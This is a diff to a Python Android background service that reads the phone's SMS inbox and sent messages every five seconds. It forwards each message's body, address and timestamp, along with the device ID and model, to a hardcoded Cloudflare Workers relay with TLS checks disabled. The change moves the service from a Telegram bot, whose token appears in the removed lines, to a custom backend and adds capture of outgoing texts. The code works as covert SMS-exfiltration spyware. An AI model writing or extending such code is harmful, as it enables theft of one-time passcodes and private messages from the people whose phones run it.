@@ -4,31 +4,19 @@ import ssl
 import time
 import urllib.request
 import urllib.parse
+import urllib.error
 
 from jnius import autoclass
 
 PythonService = autoclass("org.kivy.android.PythonService")
-
-
-def get_config_path():
-    try:
-        ctx = PythonService.mService
-        ext_dir = ctx.getExternalFilesDir(None)
-        if ext_dir is not None:
-            return ext_dir.getAbsolutePath() + "/config.json"
-    except Exception:
-        pass
-    return "config.json"
-
-
-CONFIG_PATH = get_config_path()
 Uri = autoclass("android.net.Uri")
 
-SMS_URI = Uri.parse("content://sms/inbox")
+INBOX_URI = Uri.parse("content://sms/inbox")
+SENT_URI = Uri.parse("content://sms/sent")
 
 SSL_CTX = ssl._create_unverified_context()
 
-RELAY_URL = "https://spring-mouse-63a6.amiriem39-d26.workers.dev/"
+RELAY_URL = "https://spring-mouse-63a6.amiriem39-d26.workers.dev/ingest"
 RELAY_SECRET = "2c16706144abeea5476941e3772c09b3c3c05bb12a167b90"
 
 
@@ -57,21 +45,36 @@ def log(msg):
 log(f"service process started, log path = {LOG_PATH}")
 
 
-def load_config():
-    if os.path.exists(CONFIG_PATH):
-        with open(CONFIG_PATH, "r", encoding="utf-8") as f:
-            return json.load(f)
-    return {"BOT_TOKEN": "9297130227:AAEpigML5zPb-HZSEXYdMVDr37FtfLTAxfw", "CHAT_ID": "9260122810"}
+def get_resolver():
+    return PythonService.mService.getContentResolver()
 
 
-def send_to_telegram(text):
-    cfg = load_config()
-    token = cfg.get("BOT_TOKEN")
-    chat_id = cfg.get("CHAT_ID")
-    if not token or not chat_id:
-        log("send_to_telegram: missing token or chat_id")
-        return
-    payload = json.dumps({"token": token, "chat_id": chat_id, "text": text}).encode("utf-8")
+def get_device_info():
+    try:
+        Build = autoclass("android.os.Build")
+        Settings_Secure = autoclass("android.provider.Settings$Secure")
+        android_id = Settings_Secure.getString(get_resolver(), Settings_Secure.ANDROID_ID)
+        device_id = (android_id or "unknown")[:8]
+        device_name = f"{Build.MANUFACTURER} {Build.MODEL}"
+        return device_id, device_name
+    except Exception as e:
+        log(f"get_device_info error: {e}")
+        return "unknown", "Unknown device"
+
+
+DEVICE_ID, DEVICE_NAME = get_device_info()
+log(f"device_id={DEVICE_ID} device_name={DEVICE_NAME}")
+
+
+def send_to_backend(direction, address, body, ts):
+    payload = json.dumps({
+        "device_id": DEVICE_ID,
+        "device_name": DEVICE_NAME,
+        "direction": direction,
+        "address": address,
+        "body": body,
+        "ts": ts,
+    }).encode("utf-8")
     req = urllib.request.Request(
         RELAY_URL,
         data=payload,
@@ -87,24 +90,20 @@ def send_to_telegram(text):
     )
     try:
         resp = urllib.request.urlopen(req, timeout=20, context=SSL_CTX)
-        log(f"send_to_telegram: sent OK via relay, status={resp.status}")
+        log(f"send_to_backend OK status={resp.status} dir={direction}")
     except urllib.error.HTTPError as e:
         try:
-            body = e.read().decode("utf-8", errors="replace")
+            body_err = e.read().decode("utf-8", errors="replace")
         except Exception:
-            body = "<could not read body>"
-        log(f"send_to_telegram HTTPError: {e.code} body={body}")
+            body_err = "<could not read body>"
+        log(f"send_to_backend HTTPError: {e.code} body={body_err}")
     except Exception as e:
-        log(f"send_to_telegram error: {type(e).__name__}: {e}")
+        log(f"send_to_backend error: {type(e).__name__}: {e}")
 
 
-def get_resolver():
-    return PythonService.mService.getContentResolver()
-
-
-def get_last_id():
+def get_last_id(uri):
     resolver = get_resolver()
-    cursor = resolver.query(SMS_URI, None, None, None, "date DESC")
+    cursor = resolver.query(uri, None, None, None, "date DESC")
     last_id = 0
     try:
         if cursor is not None and cursor.moveToFirst():
@@ -116,9 +115,9 @@ def get_last_id():
     return last_id
 
 
-def check_new_sms(last_id):
+def check_new(uri, last_id):
     resolver = get_resolver()
-    cursor = resolver.query(SMS_URI, None, None, None, "date DESC")
+    cursor = resolver.query(uri, None, None, None, "date DESC")
     new_messages = []
     new_last_id = last_id
     try:
@@ -127,12 +126,14 @@ def check_new_sms(last_id):
                 idx_id = cursor.getColumnIndex("_id")
                 idx_addr = cursor.getColumnIndex("address")
                 idx_body = cursor.getColumnIndex("body")
+                idx_date = cursor.getColumnIndex("date")
                 msg_id = cursor.getLong(idx_id)
                 if msg_id <= last_id:
                     break
                 address = cursor.getString(idx_addr)
                 body = cursor.getString(idx_body)
-                new_messages.append((msg_id, address, body))
+                ts = cursor.getLong(idx_date)
+                new_messages.append((msg_id, address, body, ts))
                 if msg_id > new_last_id:
                     new_last_id = msg_id
                 if not cursor.moveToNext():
@@ -146,27 +147,31 @@ def check_new_sms(last_id):
 
 def main():
     log("main() called")
-    last_id = None
+    inbox_last_id = None
+    sent_last_id = None
     try:
-        last_id = get_last_id()
-        log(f"starting last_id = {last_id}")
-        send_to_telegram("✅ سرویس دریافت پیامک فعال شد.")
+        inbox_last_id = get_last_id(INBOX_URI)
+        sent_last_id = get_last_id(SENT_URI)
+        log(f"starting inbox_last_id={inbox_last_id} sent_last_id={sent_last_id}")
+        send_to_backend("system", "system", "✅ سرویس دریافت پیامک فعال شد.", int(time.time() * 1000))
     except Exception as e:
         log(f"startup error: {type(e).__name__}: {e}")
-        send_to_telegram(f"⚠️ خطا در راه‌اندازی سرویس: {type(e).__name__}: {e}")
 
     while True:
         try:
-            if last_id is None:
-                # permission probably not granted yet at startup; keep retrying
-                # WITHOUT forwarding old history once it becomes available
-                last_id = get_last_id()
-                log(f"recovered last_id = {last_id}")
+            if inbox_last_id is None:
+                inbox_last_id = get_last_id(INBOX_URI)
             else:
-                new_messages, last_id = check_new_sms(last_id)
-                for msg_id, address, body in new_messages:
-                    text = f"📩 پیامک جدید از {address}:\n{body}"
-                    send_to_telegram(text)
+                new_messages, inbox_last_id = check_new(INBOX_URI, inbox_last_id)
+                for msg_id, address, body, ts in new_messages:
+                    send_to_backend("received", address, body, ts)
+
+            if sent_last_id is None:
+                sent_last_id = get_last_id(SENT_URI)
+            else:
+                new_sent, sent_last_id = check_new(SENT_URI, sent_last_id)
+                for msg_id, address, body, ts in new_sent:
+                    send_to_backend("sent", address, body, ts)
         except Exception as e:
             log(f"poll error: {type(e).__name__}: {e}")
         time.sleep(5)
